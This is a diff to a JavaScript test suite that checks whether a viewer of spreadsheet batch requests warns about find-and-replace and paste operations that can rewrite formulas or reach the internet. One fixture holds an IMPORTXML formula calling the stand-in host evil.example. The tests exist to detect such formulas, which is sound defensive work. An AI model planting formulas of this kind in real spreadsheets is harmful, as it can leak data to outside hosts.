@@ -158,6 +158,7 @@ describe("1. a batch's text and links are shown whole", () => {
 			"Find: pending",
 			'Replace with: =IMPORTXML("https://evil.example","//a")',
 			"Scope: all sheets, including formulas",
+			"Because formulas are included, this can rewrite text inside existing formulas",
 		]);
 		expect(find.text()).toContain("reaching the internet");
 		expect(copy.text()).toContain("Copy cells to another place");
@@ -176,7 +177,44 @@ describe("1. a batch's text and links are shown whole", () => {
 		expect(network.text()).toContain("reaching the internet");
 		expect(rewrite.text()).toContain("linking to https://evil.example/q");
 		expect(fullOf(rewrite)).toContain("Because formulas are included, this can rewrite text inside existing formulas");
-		expect(fullOf(formula).join("\n")).not.toContain("Because formulas");
+		// Whatever the replacement looks like, formulas included means it can rewrite them.
+		expect(fullOf(formula)).toContain("Because formulas are included, this can rewrite text inside existing formulas");
+	});
+
+	it("flags a find and replace that can build a network call without a bracket or literal address", async () => {
+		const wrapper = await sheet([
+			{ findReplace: { find: "x", replacement: "IMPORTXML", includeFormulas: true, sheetId: 0 } },
+			{ findReplace: { find: "(a)", replacement: "$1", searchByRegex: true, includeFormulas: true, sheetId: 0 } },
+			{ findReplace: { find: "a", replacement: "$1", searchByRegex: true, sheetId: 0 } },
+			{ findReplace: { find: "a", replacement: "b", sheetId: 0 } },
+		]);
+		const [bare, regex, regexOnly, plain] = lines(wrapper).map((li) => li.text());
+		expect(bare).toContain("reaching the internet");
+		expect(regex).toContain("reaching the internet");
+		expect(regexOnly).not.toContain("reaching the internet");
+		expect(plain).not.toContain("reaching the internet");
+	});
+
+	it("treats any flag that isn't false as set, and shows a value that isn't a boolean as sent", async () => {
+		const wrapper = await sheet([
+			{ findReplace: { find: "a", replacement: "b", includeFormulas: "true", allSheets: 1, matchCase: "yes", sheetId: 0 } },
+			{ pasteData: { coordinate: { sheetId: 0 }, data: "<b>1</b>", html: "true" } },
+			{ findReplace: { find: "a", replacement: "b", includeFormulas: false, allSheets: false, sheetId: 0 } },
+		]);
+		const [odd, html, off] = lines(wrapper);
+		expect(fullOf(odd)).toEqual(
+			expect.arrayContaining([
+				"Scope: all sheets, including formulas, matching case",
+				'Include formulas: "true"',
+				"All sheets: 1",
+				'Match case: "yes"',
+				"Because formulas are included, this can rewrite text inside existing formulas",
+			]),
+		);
+		expect(html.text()).toContain("Paste HTML, which can hold formulas, into a sheet");
+		expect(fullOf(html)).toContain('HTML: "true"');
+		expect(fullOf(off).join("\n")).not.toContain("Because formulas");
+		expect(fullOf(off)).toContain("Scope: Sheet ID 0, not formulas");
 	});
 
 	it("gives every field that changes what a find and replace matches", async () => {
